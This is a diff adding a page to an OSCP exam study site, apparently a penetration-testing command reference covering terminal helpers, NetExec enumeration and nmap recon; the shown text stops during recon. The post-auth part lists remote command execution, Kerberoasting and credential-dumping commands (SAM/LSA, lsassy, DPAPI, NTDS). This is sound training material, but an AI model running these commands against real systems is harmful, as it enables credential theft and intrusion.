@@ -1,0 +1,854 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8"><meta content="width=device-width,initial-scale=1" name="viewport">
+<title>OSCP Command Hub</title>
+<meta content="Fast operator command hub for recon, shells, exploit adaptation, and links to focused privilege escalation, credential, pivoting, web, transfer, and AD references." name="description">
+<link href="style.css" rel="stylesheet"><link href="layout.css" rel="stylesheet">
+<link href="data:image/svg+xml,%3Csvg%20xmlns=%27http://www.w3.org/2000/svg%27%20viewBox=%270%200%2064%2064%27%3E%3Crect%20width=%2764%27%20height=%2764%27%20rx=%2712%27%20fill=%27%23121318%27/%3E%3Cpath%20d=%27M15%2020l14%2012-14%2012M34%2045h15%27%20fill=%27none%27%20stroke=%27%23a49ab8%27%20stroke-width=%276%27%20stroke-linecap=%27round%27%20stroke-linejoin=%27round%27/%3E%3C/svg%3E" rel="icon">
+<link rel="stylesheet" href="study.css">
+</head>
+<body>
+<a class="skip-link" href="#main-content">Skip to content</a>
+<header class="site-header"><div class="masthead"><a class="brand" href="index.html"><b>offsec</b> / reference</a><nav class="site-groups" aria-label="Main categories"><a class="exam-tab" href="exam.html">Exam</a><a href="quick-cards.html">Cards</a><a href="enumeration.html#first-pass">Recon</a><a href="web-card.html#first">Web</a><a aria-current="true" href="lpe-card.html">Host</a><a href="ad-creds-card.html#start">AD</a><a href="foundations.html">Study</a><a href="cloud-containers.html">Platforms</a></nav><button class="search-launch" type="button" data-open-search>Search <kbd>Ctrl K</kbd></button><details class="site-directory"><summary>All pages</summary><nav class="directory-grid" aria-label="All pages and shortcuts"><div class="directory-home"><b>Home</b><a href="index.html">Offensive security reference</a></div><div><b>Exam</b><a href="exam.html">Exam card</a><a href="cheatsheet.html">Checklist</a><a href="stuck-notes.html">Stuck notes</a><a href="tracker.html">Tracker</a><a href="reporting.html">Reporting</a><a href="report-builder.html">Report builder</a><a href="reports.html">Example reports</a><a href="exam-tool-rules.html">Tool rules</a><a href="assessment.html">Assessment &amp; retest</a><a href="workflows.html">Next step &amp; fallback</a><a href="field-reporting.html">Evidence &amp; submission</a><a href="field-fallbacks.html">Exam-day fallbacks</a><a href="field-reporting-checklist.html">Reporting checklist</a></div><div><b>Quick cards</b><a href="quick-cards.html">Choose a task</a><a href="web-card.html">Web foothold</a><a href="shell-card.html">Shell and terminal</a><a href="transfer-card.html">File transfer</a><a href="lpe-card.html">Privilege escalation</a><a href="ad-creds-card.html">AD credentials</a><a href="host-creds-card.html">Standalone credentials</a><a href="access-card.html">Credential access</a><a href="creds-card.html">Credential sources</a><a href="scripts-card.html">Run or adapt a script</a><a href="powershell-card.html">PowerShell scripts</a><a href="database-card.html">Database session</a><a href="pivot-card.html">Pivot and route</a></div><div><b>Enumerate</b><a href="enumeration.html">Enumeration</a><a href="services.html">Services</a><a href="output.html">Tool output</a><a href="recognize.html">Recognize → Verify</a><a href="field-autorecon.html">AutoRecon guide</a></div><div><b>Web</b><a href="web.html">Web decisions</a><a href="web-manual.html">Manual workbench</a><a href="browser-security.html">Browser &amp; federation</a></div><div><b>Exploit</b><a href="tools.html" aria-current="page">Command hub</a><a href="chains.html">Chaining</a><a href="transfers.html">File movement</a><a href="privesc.html">Privilege escalation</a><a href="penelope.html">Penelope guide</a><a href="evil-winrm.html">Evil-WinRM</a><a href="tool-sources.html">Tool sources &amp; build</a><a href="credentials.html">Credentials</a><a href="pivoting.html">Pivoting</a><a href="credential-workflows.html">Credential tasks</a><a href="script-workflows.html">Script tasks</a><a href="dll-hijack-workflow.html">DLL hijacking</a></div><div><b>AD</b><a href="ad.html">Active Directory</a><a href="nxc-modules.html">NetExec modules</a><a href="kerberos-workflows.html">Kerberos tickets</a><a href="identity-workflows.html">Identity workflows</a><a href="field-bloodhound.html">BloodHound guide</a></div><div><b>Study</b><a href="foundations.html">Foundations</a><a href="study.html">PEN-200 study</a><a href="advanced.html">Specialist labs</a><a href="htb.html">HTB workflow</a><a href="references.html">References</a><a href="oscp-crosswalk.html">OSCP coverage check</a><a href="recognition-static.html">Static recognition catalog</a><a href="checklist-static.html">Static checklist</a></div><div><b>Platforms</b><a href="cloud-containers.html">Cloud &amp; containers</a><a href="source-ci.html">Source &amp; CI/CD</a><a href="platforms.html">Hosts, networks &amp; devices</a><a href="binary-forensics.html">Binary, forensics &amp; crypto</a></div><div class="directory-shortcuts"><b>Direct section shortcuts</b><a href="oscp-function-compatibility.html?study=pen200">OSCP tool function audit</a><a href="reporting.html#nav-qa">Report final QA</a><a href="study.html#nav-scanning">Vulnerability-scanning theory</a><a href="privesc.html#linux-privilege-escalation-manual-fallback">Manual Linux privilege escalation</a><a href="privesc.html#windows-privilege-escalation-manual-fallback">Manual Windows privilege escalation</a><a href="tools.html#shells-and-transfer-writable-directories">Writable-directory checks</a><a href="privesc.html#windows-privilege-escalation-mimikatz">Mimikatz</a><a href="tools.html#operator-qol">Terminal and file helpers</a><a href="enumeration.html#niche">Niche enumeration</a><a href="web-manual.html#stuck">Manual web: stuck protocol</a><a href="nxc-modules.html#nav-lsassy-under-pressure">lsassy troubleshooting</a><a href="output.html#reading-contract">How to interpret tool output</a><a href="identity-workflows.html#adcs-taxonomy">Certificate taxonomy</a><a href="oscp-crosswalk.html#bok-map">Current public OSCP crosswalk</a><a href="credential-workflows.html#ad-credential-flow">AD credential route</a><a href="credential-workflows.html#standalone-credential-flow">Standalone credential route</a><a href="script-workflows.html#run-enumerator">Run one enumerator</a><a href="transfer-card.html#verify">Verify a transferred file</a><a href="database-card.html#context">Database identity and capability</a></div><div class="directory-added"><b>Build &amp; research</b><a href="poc-build-hub.html">PoC build &amp; repair</a><a href="kali-cpp-poc-card.html">Kali C/C++ PoC build</a><a href="exploit-research.html">Exploit research</a></div><div class="directory-improvements"><b>Exam &amp; recovery</b><a href="diagnostic-hub.html">Error-first diagnostics</a><a href="oscp-command-quickcheck.html">OSCP command labels</a><a href="tool-readiness.html">Local tool preflight</a><a href="offline-use.html">Offline reference</a></div><div class="directory-privileges"><b>Windows token rights</b><a href="whoami-priv-card.html">whoami /priv quick triage</a><a href="windows-privilege-baselines.html">All 36 privileges</a><a href="runascs-reference.html">RunasCs execution</a><a href="windows-token-effective-access.html">Token and effective access</a><a href="gpo-control-workflow.html">GPO control workflow</a><a href="runascs-failure-matrix.html">RunasCs failure analysis</a><a href="oscp-workflow-eligibility.html">OSCP workflow eligibility</a><a href="windows-privilege-playbooks.html">Eight privilege playbooks</a></div><div class="directory-privilege-playbooks"><b>Privilege playbooks</b><a href="windows-privilege-playbooks.html">Eight privilege routes</a><a href="windows-token-context.html">Token and access context</a><a href="gpo-control-impact.html">GPO impact</a><a href="windows-privilege-failures.html">Failure diagnosis</a></div><div class="directory-local-labs"><b>Local services and labs</b><a href="local-service-access.html">Native clients and local services</a></div></nav></details></div><nav class="page-tabs" aria-label="Exploit pages"><a href="tools.html" aria-current="page">Command hub</a><a href="chains.html">Chaining</a><a href="script-workflows.html">Script tasks</a><a href="tool-sources.html">Tool sources &amp; build</a></nav></header><div class="reference-utilities" data-layout-ui=""><details class="oscp-safety-banner" id="oscp-tool-policy-warning"><summary>OSCP tool rules</summary><div class="utility-body"><strong>Check the function and prerequisites.</strong> Tool names do not grant permission. Verify exact flags, modules, spoofing/automation restrictions, and Metasploit one-target limits. <a href="oscp-tool-safety.html?study=pen200">Review tool eligibility and command prerequisites</a>.</div></details><details class="study-settings"><summary>Study settings</summary><div class="study-bar" data-layout-ui=""><label for="study-mode-select">Study mode</label><select id="study-mode-select" disabled><option value="all">All content</option><option value="pen200">OSCP / PEN-200</option><option value="gxpn">GXPN</option><option value="gxcs">GXCS</option><option value="gxpt">GXPT</option><option value="osep">OSEP</option><option value="cissp">CISSP</option><option value="cpts">CPTS</option></select><button type="button" class="btn" id="study-mode-apply" disabled>Apply</button><a href="study-hub.html">Study routes</a><a href="index.html?study=all#encyclopedia-map">All content</a><p class="study-mode-status" id="study-mode-status" role="status" aria-live="polite">Study controls need JavaScript. The static Study routes and All content links work without it.</p><div class="study-save-actions" id="study-save-actions" hidden><button class="btn" type="button" id="study-switch-export">Export study recovery</button><button class="btn" type="button" id="study-switch-continue">Continue after export</button><button class="btn" type="button" id="study-switch-cancel">Stay on this page</button></div></div>
+</details></div><noscript><div class="wrap script-fallback"><strong>JavaScript is disabled.</strong> Read with All pages, topic links and browser Find. <a href="recognition-static.html">Static recognition catalog</a> · <a href="checklist-static.html">Static checklist</a> · <a href="workflows.html#manual-journal">Manual tracker</a>. Saved OSCP filters and progress do not apply.</div><style>.back-top{position:static;display:block;width:max-content;margin:1rem}.site-header{position:relative}.masthead{display:flex;flex-wrap:wrap;align-items:center}.masthead .brand{flex:0 1 auto;min-width:0}.site-directory{flex:0 1 auto;min-width:0;max-width:100%}.site-directory[open]{flex:0 0 100%}.site-directory[open]>summary{width:max-content;max-width:100%}.site-directory .directory-grid{position:static;width:100%;max-height:none;overflow:visible}.search-launch,.jump-toolbar,.topic-filter-label,#topic-filter,.rx-search,.rx-chips,.rx-evidence,.copy,.mode-switch,.controls,.picker-controls,.filterbar,.transfer-picker,.transfer-search,.bar{display:none!important}.site-directory{display:block!important}</style></noscript>
+<main class="wrap" data-card-density="disclosure" data-collapse="h2" id="main-content" tabindex="-1"><h1>Command hub</h1>
+<aside class="callout good novice-primer">New to this? This page is a <strong>grab-bag of ready commands</strong> for recon, getting a shell, and adapting exploits. If you know what you want to do, use the matching <a href="quick-cards.html">quick card</a> instead; come here for the exact flag or a one-liner you half-remember.</aside><section class="task-card-section" id="native-first-access"><h2>Local service before tunnel</h2><p>After a new shell or identity, check the service from that host: existing client → installed provider → one forwarded port → broader routing. <a href="local-service-access.html#sqlcmd">SQLCMD and .NET</a> · <a href="local-service-access.html#loopback">Ligolo agent localhost</a> · <a href="local-service-access.html#chisel">Chisel reverse port</a> · <a href="local-service-access.html#failures">Failure checks</a>.</p></section>
+<h2>Tool capability and native fallback references</h2><nav class="task-route-grid" aria-label="Related tool references"><a href="windows-native-fallbacks.html"><strong>Native Windows fallbacks</strong><span>Kerberos, services, DLLs and permissions</span></a><a href="powerup-reference.html"><strong>PowerUp / PowerSploit</strong><span>Escalation enumeration and native verification</span></a><a href="mimikatz-reference.html"><strong>Mimikatz</strong><span>Windows tickets, DPAPI and credential modules</span></a><a href="impacket-reference.html"><strong>Impacket</strong><span>Remote Kerberos, SMB, RPC and services</span></a><a href="empire-reference.html"><strong>Empire</strong><span>Agents, modules, scripts, server, Starkiller</span></a></nav>
+<p class="note"><a href="script-workflows.html">Script task workflows</a> · <a href="scripts-card.html">Script execution card</a> · <a href="credential-workflows.html">Credential task workflows</a>.</p><p class="lede">Keep this page fast: operator QoL, first-line recon, shell acquisition, and exploit adaptation live here. Deep workflows now have their own destinations so you can land directly on privilege escalation, credentials, pivoting, file movement, web, or Active Directory. <span class="note">One-screen versions: <a href="web-card.html">web foothold</a>, <a href="shell-card.html">shells &amp; transfers</a>, <a href="lpe-card.html">LPE</a>, <a href="creds-card.html">creds dump</a>, <a href="pivot-card.html">pivoting</a> quick cards.</span></p>
+<div aria-label="Specialist operational references" class="cards command-routes">
+<a class="card" href="privesc.html"><h2 class="visually-hidden">Command reference</h2><h3>Privilege escalation</h3><p>Linux and Windows escalation workflows, manual fallbacks, stored secrets and exploit triage.</p></a>
+<a class="card" href="credentials.html"><h3>Credentials</h3><p>Identify, recover, crack and carefully validate credential material.</p></a>
+<a class="card" href="pivoting.html"><h3>Pivoting</h3><p>Ligolo-ng, Chisel, SSH and multi-hop route construction.</p></a>
+<a class="card" href="transfers.html"><h3>File movement</h3><p>Choose transfer methods by OS, direction, channel and available access.</p></a>
+<a class="card" href="web.html"><h3>Web decisions</h3><p>Use the canonical web/API playbook instead of duplicating exploit detail here.</p></a>
+<a class="card" href="ad.html"><h3>Active Directory</h3><p>Use the AD playbook and NetExec module guide for directory-specific operations.</p></a>
+</div>
+
+
+<div class="bar"><div class="bar-in"><input aria-label="Search commands on this page" id="q" placeholder="filter command hub…  /" type="search"><span class="tally" id="tal"></span></div></div>
+<div id="doc">
+<section class="block" data-sec="operator qol">
+<div class="jump-toolbar" data-layout-ui=""><label for="section-jump">On this page</label><select id="section-jump"><option value="">Jump to a section…</option><option value="operator-qol">Terminal and file helpers</option><option value="netexec-first">NetExec first</option><option value="recon">Recon</option><option value="shells-and-transfer">Shells and transfer</option><option value="exploit-adaptation">Exploit adaptation</option><option value="remediation">Destructive &amp; state-changing actions — remediation</option><option value="access-recovery">Access recovery</option><option value="runtime-workflows">Runtime and cloud handoffs</option><option value="binary-volume">Binary and forensic workflows</option></select><button class="topics-toggle" type="button" aria-controls="topic-directory" aria-expanded="false">Topics</button></div><details class="topic-directory" data-layout-ui="" id="topic-directory"><summary>Browse every topic on this page <span>56</span></summary><label class="topic-filter-label" for="topic-filter">Filter topic titles</label><input id="topic-filter" type="search" placeholder="Find a subsection…"><nav aria-label="All topics on this page"><ul class="topic-list"><li class="topic-major"><a href="#operator-qol">Terminal and file helpers</a></li><li class="topic-minor"><a href="#operator-qol-tmux-workspace">tmux workspace</a></li><li class="topic-minor"><a href="#operator-qol-session-recovery">Session recovery</a></li><li class="topic-minor"><a href="#operator-qol-readable-navigation">Readable navigation</a></li><li class="topic-minor"><a href="#operator-qol-local-loot-triage">Local loot triage</a></li><li class="topic-minor"><a href="#operator-qol-archive-recovery">Archive recovery</a></li><li class="topic-major"><a href="#netexec-first">NetExec first</a></li><li class="topic-minor"><a href="#netexec-first-protocol-map">Protocol map</a></li><li class="topic-minor"><a href="#netexec-first-credential-validation">Credential validation</a></li><li class="topic-minor"><a href="#netexec-first-smb-host-map">SMB host map</a></li><li class="topic-minor"><a href="#netexec-first-ldap-domain-map">LDAP domain map</a></li><li class="topic-minor"><a href="#netexec-first-post-auth-actions">Post-auth actions</a></li><li class="topic-minor"><a href="#netexec-first-feature-safety">Feature safety</a></li><li class="topic-major"><a href="#recon">Recon</a></li><li class="topic-minor"><a href="#recon-port-discovery">Port discovery</a></li><li class="topic-minor"><a href="#recon-lightweight-triage">Lightweight vulnerability triage</a></li><li class="topic-minor"><a href="#recon-nse-playbook">NSE script playbook</a></li><li class="topic-minor"><a href="#recon-hostnames-and-vhosts">Hostnames and vhosts</a></li><li class="topic-minor"><a href="#recon-content-discovery">Content discovery</a></li><li class="topic-minor"><a href="#recon-metadata-and-offline-loot">Metadata and offline loot</a></li><li class="topic-minor"><a href="#recon-smb">SMB</a></li><li class="topic-minor"><a href="#recon-snmp">SNMP</a></li><li class="topic-minor"><a href="#recon-other-services">Other services</a></li><li class="topic-minor"><a href="#recon-port-knocking">Port knocking</a></li><li class="topic-minor"><a href="#recon-cloud-aws-s3">Cloud / AWS S3</a></li><li class="topic-major"><a href="#shells-and-transfer">Shells and transfer</a></li><li class="topic-minor"><a href="#shells-and-transfer-listeners">Listeners</a></li><li class="topic-minor"><a href="#shells-and-transfer-penelope">Penelope (OSCP mode)</a></li><li class="topic-minor"><a href="#shells-and-transfer-reverse-shells">Reverse shells</a></li><li class="topic-minor"><a href="#device-guide-reverse-shell-choice">Choose the shell and isolate callback failures</a></li><li class="topic-minor"><a href="#shells-and-transfer-bind-shells">Bind-shell fallback</a></li><li class="topic-minor"><a href="#shells-and-transfer-stabilize">Stabilize</a></li><li class="topic-minor"><a href="#shells-and-transfer-windows-interactive">Windows: fully interactive shell (ConPtyShell) and nc.exe</a></li><li class="topic-minor"><a href="#shells-and-transfer-payload-generation">Payload generation</a></li><li class="topic-minor"><a href="#device-guide-payload-handler">Payload and handler pairing</a></li><li class="topic-minor"><a href="#shells-and-transfer-file-transfer">File transfer</a></li><li class="topic-minor"><a href="#device-guide-transfer-choice">Choose a transfer route without guessing</a></li><li class="topic-minor"><a href="#shells-and-transfer-writable-directories">Writable-directory checks</a></li><li class="topic-minor"><a href="#nav-cmd-fallback">CMD fallback</a></li><li class="topic-minor"><a href="#device-guide-write-versus-execute">What a successful write check does—and does not—prove</a></li><li class="topic-minor"><a href="#shells-and-transfer-upload-receiver">Upload receiver</a></li><li class="topic-minor"><a href="#device-guide-upload-receiver">Receiver safety and troubleshooting</a></li><li class="topic-minor"><a href="#shells-and-transfer-client-side-lnk-library-ms">Client-side (.lnk / Library-ms)</a></li><li class="topic-minor"><a href="#shells-and-transfer-word-macro">Microsoft Word macro gate</a></li><li class="topic-minor"><a href="#shells-and-transfer-libreoffice-odt-macro">LibreOffice / ODT macro</a></li><li class="topic-major"><a href="#exploit-adaptation">Exploit adaptation</a></li><li class="topic-minor"><a href="#exploit-adaptation-unfamiliar-service">Unfamiliar service or version</a></li><li class="topic-minor"><a href="#exploit-adaptation-repair">Repair and porting</a></li><li class="topic-minor"><a href="#exploit-adaptation-repair-checklist">Adaptation checklist when the PoC fails</a></li><li class="topic-minor"><a href="#exploit-adaptation-metasploit">Bounded Metasploit workflow</a></li><li class="topic-minor"><a href="#exploit-adaptation-av">AV-aware delivery</a></li><li class="topic-major"><a href="#remediation">Destructive &amp; state-changing actions — remediation</a></li><li class="topic-major"><a href="#access-recovery">Access recovery</a></li><li class="topic-minor"><a href="#access-recovery-minimal-recovery">Minimal recovery</a></li><li class="topic-major"><a href="#runtime-workflows">Runtime and cloud handoffs</a></li><li class="topic-major"><a href="#binary-volume">Binary and forensic workflows</a></li></ul></nav><p class="topic-empty" hidden>No matching titles. Use Search site to search inside the notes.</p></details><h2 id="operator-qol" data-topic-aliases="Operator QoL">Terminal and file helpers</h2><details class="study-compatibility" data-layout-ui="" data-study-modes="gxpt"><summary>Study relevance: GXPT</summary><div><ul><li data-study-tag="gxpt"><strong>GXPT P04 · Direct</strong><br>Related baseline material for Linux-based testing tools; the remaining required depth is: Native/manual variants and tool-version failure exercises. <a href="study-gxpt.html#objective-map">Route status</a> · <a href="https://www.giac.org/certifications/experienced-penetration-tester-gxpt">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li></ul></div></details>
+<div class="callout"><strong>Friction rule:</strong> use these locally to preserve attention and recover quickly. They organize terminals and collected files; they do not select or execute an exploit.</div>
+<details class="block sub operator-card" open=""><summary id="operator-qol-tmux-workspace">tmux workspace</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code>sudo apt install tmux
+tmux new -s oscp
+
+# Prefix is Ctrl-b
+# Ctrl-b c     new window       Ctrl-b ,     rename window
+# Ctrl-b %     vertical split   Ctrl-b "     horizontal split
+# Ctrl-b d     detach
+tmux attach -t oscp
+tmux ls</code></pre>
+</div></details>
+<details class="block sub operator-card"><summary id="operator-qol-session-recovery">Session recovery</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code># Increase scrollback before work starts
+tmux set-option -g history-limit 50000
+
+# Save the current pane's complete retained history
+tmux capture-pane -p -S - &gt; pane-history.txt
+
+# Optional: record a local terminal from this point until exit
+script -q -f terminal-session.log
+exit</code></pre>
+<div class="callout warn"><strong>Logs contain secrets:</strong> pane captures and <code>script</code> transcripts can include passwords, tokens, hashes and proof output. Keep them local, restrict access, and delete unneeded copies.</div>
+</div></details>
+<details class="block sub operator-card"><summary id="operator-qol-readable-navigation">Readable navigation</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code>sudo apt install eza bat fd-find
+
+# Debian-derived systems may expose bat/fd as batcat/fdfind
+command -v bat &gt;/dev/null || alias bat=batcat
+command -v fd  &gt;/dev/null || alias fd=fdfind
+
+eza -lah --group-directories-first
+eza --tree --level=2 loot/
+bat --style=plain --paging=always loot/config.txt
+fd -HI -t f 'pass|secret|config|backup' loot/</code></pre>
+<div class="callout"><strong>Use for recognition:</strong> these commands make paths and files easier to scan; <code>rg</code> below remains the better tool for searching file contents.</div>
+</div></details>
+<details class="block sub operator-card"><summary id="operator-qol-local-loot-triage">Local loot triage</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code>sudo apt install ripgrep fzf
+
+# Search contents recursively; -uuu includes hidden and ignored files
+rg -uuu -n -i 'pass(word|wd)?|secret|token|api.?key|connection.?string' loot/
+
+# Select a collected file interactively, then inspect it
+file=$(find loot -type f -print 2&gt;/dev/null | fzf) &amp;&amp; file "$file"
+
+# Scope searches to local copies. Do not send exam data to online services.</code></pre>
+</div></details>
+<details class="block sub operator-card"><summary id="operator-qol-archive-recovery">Archive recovery</summary><div class="operator-card-body">
+<pre><button class="copy" type="button">copy</button><code>sudo apt install 7zip unzip zip
+
+# Identify and preserve the original before trying tools
+file artifact
+sha256sum artifact
+
+# Inspect and test before extraction
+7z l artifact
+7z t artifact
+unzip -t artifact.zip
+zipinfo -1 artifact.zip
+tar -tf artifact.tar
+
+# Extract into a new, unprivileged directory
+mkdir -p extracted
+7z x artifact -oextracted/
+
+# Re-identify nested or misleadingly named files
+find extracted -type f -exec file -- {} +</code></pre>
+<div class="callout warn"><strong>Untrusted archives:</strong> review member paths before extraction, never extract as root, and use a new directory. A renamed extension does not determine the real format.</div>
+</div></details>
+</section><section class="block" data-sec="netexec first">
+<p class="callout"><strong>Link the steps:</strong> use <a href="chains.html#template-contract">template prerequisites</a> and <a href="chains.html">Chaining</a> to connect a finding to the next proven capability.</p>
+<h2 id="netexec-first">NetExec first</h2><p class="chain-link"><a href="output.html#netexec-results">Decode NetExec authentication and administrative checks</a></p>
+<div class="callout good"><strong>Need a module such as <code>lsassy</code>, or every flag for one protocol?</strong> Use the dedicated <a href="nxc-modules.html">NetExec guide</a> (<a href="nxc-modules.html#protocols">protocol use cases</a>, <a href="nxc-modules.html#all-modules">every module</a>) to list what your installed build actually provides, inspect module-specific options, check prerequisites and side effects, and separate lower-impact enumeration from credential access or exam-sensitive behavior.</div>
+<details class="block sub operator-card" open=""><summary id="netexec-first-protocol-map">Protocol map</summary><div class="operator-card-body">
+<p class="note">For NFS, use native discovery first: current NetExec automatically probes root escape. See <a href="services.html#svc-111-2049">NFS behavior and alternatives</a>.</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc --version
+nxc --help
+nxc "${PROTOCOL:?set PROTOCOL to a supported nxc protocol}" --help
+
+# Current protocols: SMB, SSH, LDAP, FTP, WMI, WinRM, RDP, VNC, MSSQL, NFS
+# Discover ports with Nmap first; select the matching NetExec protocol.</code></pre>
+</div></details>
+<details class="block sub operator-card"><summary id="netexec-first-credential-validation">Credential validation</summary><div class="operator-card-body">
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># validate one known pair only against services Nmap found
+nxc smb   "$RANGE" -u "$U" -p "$P" --log nxc-smb.log
+nxc ssh   "$IP"    -u "$U" -p "$P" --log nxc-ssh.log
+nxc winrm "$IP"    -u "$U" -p "$P" --log nxc-winrm.log   # (Pwn3d!) → Evil-WinRM shell
+nxc rdp   "$IP"    -u "$U" -p "$P" --log nxc-rdp.log
+nxc mssql "$IP"    -u "$U" -p "$P" --log nxc-mssql.log
+
+# paired files: user line 1 maps to password line 1; check lockout first
+nxc smb "$RANGE" -u users.txt -p passwords.txt --no-bruteforce --continue-on-success</code></pre>
+</div></details>
+<details class="block sub operator-card"><summary id="netexec-first-smb-host-map">SMB host map</summary><div class="operator-card-body">
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$RANGE"                                      # host, OS, domain, signing, SMBv1
+nxc smb "$DC" -u '' -p '' --shares --pass-pol        # null-session checks
+nxc smb "$RANGE" -u "$U" -p "$P" --shares READ
+nxc smb "$RANGE" -u "$U" -p "$P" --local-groups           # local groups
+nxc smb "$RANGE" -u "$U" -p "$P" --loggedon-users        # local admin required
+nxc smb "$IP" -u "$U" -p "$P" -M spider_plus             # metadata only by default
+nxc smb "$IP" -u "$U" -p "$P" --share SHARE --get-file '\path\file' ./file</code></pre>
+</div></details>
+<details class="block sub operator-card"><summary id="netexec-first-ldap-domain-map">LDAP domain map</summary><div class="operator-card-body">
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc ldap "$DC" -u "$U" -p "$P" --users --active-users --groups --dc-list
+nxc ldap "$DC" -u "$U" -p "$P" --users-export users.txt
+nxc ldap "$DC" -u "$U" -p "$P" --query '(objectClass=user)' 'sAMAccountName description info comment'
+nxc ldap "$DC" -u "$U" -p "$P" --bloodhound --collection All --dns-server "$DC"
+nxc ldap "$DC" -u "$U" -p "$P" --asreproast asrep.txt
+nxc ldap "$DC" -u "$U" -p "$P" --kerberoasting kerb.txt
+nxc ldap "$DC" -u "$U" -p "$P" --gmsa
+nxc ldap "$DC" -u "$U" -p "$P" -M maq
+nxc smb "$RANGE" -u "$U" -p "$P" --laps                 # log in as local admin using each host's LAPS password</code></pre>
+</div></details>
+<details class="block sub operator-card"><summary id="netexec-first-post-auth-actions">Post-auth actions</summary><div class="operator-card-body">
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># explicit execution only after confirming the account is an administrator
+nxc smb "$IP" -u "$U" -p "$P" -x 'whoami' --exec-method wmiexec
+nxc wmi "$IP" -u "$U" -p "$P" -x 'whoami'
+nxc mssql "$IP" -u "$U" -p "$P" -q 'SELECT name FROM master.dbo.sysdatabases;'
+nxc mssql "$IP" -u "$U" -p "$P" -x 'whoami'              # xp_cmdshell
+# credential dumping, in ladder order (local admin -&gt; DC)
+nxc smb "$IP" -u "$U" -p "$P" --sam --lsa
+nxc smb "$IP" -u "$U" -p "$P" -M lsassy
+nxc smb "$IP" -u "$U" -p "$P" --dpapi
+nxc smb "$DC" -u "$U" -p "$P" --ntds --user krbtgt       # replication rights required
+nxc smb "$DC" -u "$U" -p "$P" --ntds                     # full, only when needed</code></pre>
+<p class="note">Order, prerequisites and reuse checks: <a href="nxc-modules.html#dump-ladder">NetExec enumerate → dump ladder</a>.</p>
+</div></details>
+<details class="block sub operator-card"><summary id="netexec-first-feature-safety">Feature safety</summary><div class="operator-card-body">
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># SMB example: repeat with the observed protocol when needed.
+nxc smb -L
+nxc smb -M "${MODULE:?choose one module from the list}" --options
+
+# A permitted tool can expose prohibited features. Do not run modules that
+# automate exploitation, spoof traffic, or invoke another restricted action.
+# Prefer explicit enumeration flags; record intent and output with --log FILE.</code></pre>
+</div></details>
+</section><section class="block" data-sec="recon">
+<h2 id="recon">Recon</h2><div class="table-wrap"><table><caption>Pick the next recon command from observed evidence</caption><thead><tr><th>Signal from the first pass</th><th>Open</th><th>Interpret before continuing</th></tr></thead><tbody>
+<tr><td>Unknown TCP or UDP exposure, or a service banner that needs confirmation</td><td><a href="#recon-port-discovery">Port discovery</a></td><td>Separate an open port from a proven application. Recheck an unexpected result with a targeted probe; a TCP-only scan says nothing about UDP.</td></tr>
+<tr><td>HTTP or HTTPS listener, observed site, redirect, or virtual host</td><td><a href="#recon-content-discovery">Content discovery</a></td><td>Browse one baseline request first. Match scheme, hostname, port, path and observed stack; compare candidates against redirects and soft 404 responses. See the <a href="web-card.html#first">web first pass</a>.</td></tr>
+<tr><td>SMB on 445/139 or a Windows host with shares to investigate</td><td><a href="#recon-smb">SMB</a></td><td>A banner reveals context, not share rights. Distinguish null, guest and known-user access; record share name and read/write result. See <a href="services.html">service interpretation</a>.</td></tr>
+<tr><td>SNMP on UDP 161 or an observed community string</td><td><a href="#recon-snmp">SNMP</a></td><td>A response establishes that a community works for that view. Read process, interface or system data for a concrete next lead; a timeout does not prove SNMP is absent.</td></tr>
+<tr><td>LDAP, RPC/NFS, VNC, TLS or IKE indicated by the scan</td><td><a href="#recon-other-services">Other services</a></td><td>Run the matching service-specific probe. Naming contexts, exports, certificates and no-auth checks are leads; confirm access and scope before using them.</td></tr>
+</tbody></table></div><p class="note">Record <strong>observation → hypothesis → one selected probe → result → next action</strong>. These command cards are shortcuts; <a href="enumeration.html#first-pass">the enumeration flow</a> and <a href="output.html">output guide</a> explain ambiguous responses.</p>
+<details class="study-compatibility" data-layout-ui="" data-study-modes="gxpt"><summary>Study relevance: GXPT</summary><div><ul><li data-study-tag="gxpt"><strong>GXPT P04 · Direct</strong><br>Related baseline material for Linux-based testing tools; the remaining required depth is: Native/manual variants and tool-version failure exercises. <a href="study-gxpt.html#objective-map">Route status</a> · <a href="https://www.giac.org/certifications/experienced-penetration-tester-gxpt">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li></ul></div></details>
+<details class="block sub operator-card" open=""><summary id="recon-port-discovery">Port discovery</summary><div class="operator-card-body">
+<p class="note" role="note"><strong>Illustrative template — not runnable as shown.</strong> Replace the redacted or angle-bracket values with verified values before adapting these commands. Copy is disabled for this example.</p><pre data-copy-kind="sketch" data-template-risk="unfilled">
+
+<code># full TCP first; add a fixed --min-rate only after checking for packet loss
+nmap -p- -Pn -oA full $IP
+PORTS=$(awk -F/ '/^[0-9]+\/tcp[[:space:]]+open[[:space:]]/ {print $1}' full.nmap | paste -sd,)
+if [ -n "$PORTS" ]; then nmap -sCV -Pn -p "$PORTS" -oA deep "$IP"; else echo 'No open TCP ports parsed; inspect full.nmap'; fi
+
+# suspected AD host: identify the domain-facing services together
+nmap -sV -Pn -p53,88,135,139,389,445,464,636,3268,3269,3389,5985 $IP -oA ad-ports
+
+# UDP separately — TCP-only scanning cannot see UDP services
+sudo nmap -sU --top-ports 50 -Pn "$IP"
+
+# One-shot wrappers may launch other tools: review the actual plugins and options;
+# some features can violate exam restrictions. Review outputs manually; speed is not completeness.
+sudo apt install autorecon rustscan     # current Kali; AutoRecon also: pipx install git+https://github.com/Tib3rius/AutoRecon.git
+command -v autorecon                    # locate the operator's installed executable
+sudo env "PATH=$PATH" autorecon "$IP"     # root is required for the default UDP plugin
+# Inspect results/&lt;target&gt;/scans/_commands.log and plugin errors; verify TCP and UDP output.
